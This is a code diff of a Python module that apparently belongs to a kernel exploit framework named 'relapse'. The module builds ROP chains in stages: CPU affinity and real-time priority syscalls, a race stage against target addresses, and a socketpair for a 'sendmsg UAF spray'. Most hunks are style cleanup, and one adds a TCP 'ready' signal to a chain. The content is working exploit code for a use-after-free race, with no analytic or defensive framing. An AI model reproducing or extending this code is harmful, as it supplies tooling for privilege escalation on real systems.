@@ -7,7 +7,8 @@ This module is a mixin: RelapseStageMixin is inherited by RelapseOrchestrator
 in relapse.py, which provides __init__, _new_rop, _reload_dest, etc.
 """
 import struct
-from rop import AIO_REQ_SIZE, AF_UNIX, SOCK_STREAM
+
+from rop import AF_UNIX, AIO_REQ_SIZE, SOCK_STREAM
 
 
 class RelapseStageMixin:
@@ -239,7 +240,7 @@ class RelapseStageMixin:
     # ── AIO setup stages ────────────────────────────────────────────
 
     def stage_get_affinity(self):
-        print(f'[relapse] Stage: get_affinity')
+        print('[relapse] Stage: get_affinity')
         r = self._new_rop()
         self._diag_marker(r, b'S:GET_AF')
         S = self.SCRATCH
@@ -327,7 +328,7 @@ class RelapseStageMixin:
     # ── Race stages ─────────────────────────────────────────────────
 
     def stage_race_load(self, group_ids_data, group_count, target1_rva, target2_rva):
-        print(f'[relapse] Stage: race_load')
+        print('[relapse] Stage: race_load')
         r = self._new_rop()
         self._diag_marker(r, b'S:RACE_L')
         S = self.SCRATCH
@@ -338,7 +339,6 @@ class RelapseStageMixin:
         template = S + 0x1F30
         req_size = AIO_REQ_SIZE
         n_reqs = t['requests']
-        LOAD = r._lc(r.fw.lc['load_rdi'])
         for i in range(group_count):
             gid = struct.unpack_from('<I', group_ids_data, i * 4)[0]
             r.pop_rax(gid)
@@ -559,7 +559,7 @@ class RelapseStageMixin:
 
     def stage_unpin_cpu(self):
         """Restore normal scheduling: all cores, no rtprio."""
-        print(f'[relapse] Stage: unpin_cpu')
+        print('[relapse] Stage: unpin_cpu')
         r = self._new_rop()
         self._diag_marker(r, b'S:UNPIN_')
         S = self.SCRATCH
@@ -579,7 +579,6 @@ class RelapseStageMixin:
 
         SYS_RTPRIO_THREAD = 0x1D2
         RTP_SET = 1
-        RTP_PRIO_NORMAL = 0
         rtprio_buf = S + 0xA20
         r.pop_rax(0)
         r.pop_rdi(rtprio_buf); r.store()
@@ -594,7 +593,7 @@ class RelapseStageMixin:
     def stage_setup_spray_socket(self):
         """Create a socketpair for the sendmsg UAF spray.
         Returns 8B: [spray_fd0(4), spray_fd1(4)]."""
-        print(f'[relapse] Stage: setup_spray_socket')
+        print('[relapse] Stage: setup_spray_socket')
         r = self._new_rop()
         self._diag_marker(r, b'S:SPRAYS')
         S = self.SCRATCH
@@ -621,7 +620,6 @@ class RelapseStageMixin:
         r = self._new_rop()
         self._diag_marker(r, b'S:RFSP__')
         S = self.SCRATCH
-        t = self.tune
         group_ids_addr = S + 0x1200
         states_buf = S + 0x1400
 
@@ -1077,6 +1075,8 @@ class RelapseStageMixin:
         r.pop_rdx(8)
         r.pop_rsi(CONN_FD)
         r.call_n(r.fw.sn['plt_memcpy'])
+        ready_slot = r.tcp_send(4)
+        r.set(ready_slot, S + 0x1F00)
         r.align()
         r.set_r8(0)
         r.pop_rax(0x1D)
@@ -1095,7 +1095,7 @@ class RelapseStageMixin:
 
     def stage_socket_ipv6_pair(self):
         """Create two AF_INET6 SOCK_DGRAM sockets. Returns 8B: [fd0(4), fd1(4)]."""
-        print(f'[relapse] Stage: socket_ipv6_pair')
+        print('[relapse] Stage: socket_ipv6_pair')
         r = self._new_rop()
         self._diag_marker(r, b'S:SOCKET')
         S = self.SCRATCH
@@ -1177,7 +1177,7 @@ class RelapseStageMixin:
 
     def stage_create_single_pipe(self):
         """Create one blocking pipe pair. Returns 8B: [rd(4), wr(4)]."""
-        print(f'[relapse] Stage: create_single_pipe')
+        print('[relapse] Stage: create_single_pipe')
         r = self._new_rop()
         self._diag_marker(r, b'S:CREATE')
         S = self.SCRATCH
